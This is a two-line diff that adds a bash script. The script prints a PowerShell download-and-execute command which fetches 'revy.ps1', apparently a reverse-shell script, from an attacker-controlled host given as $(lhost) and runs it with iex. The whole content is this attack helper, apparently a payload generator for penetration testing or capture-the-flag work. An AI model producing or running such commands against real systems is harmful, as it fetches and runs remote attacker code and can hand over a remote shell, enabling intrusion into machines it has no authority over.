@@ -1,0 +1,2 @@
+#!/bin/bash
+echo "powershell -c iex(wget -usebasicparsing http://$(lhost)/revy.ps1)"
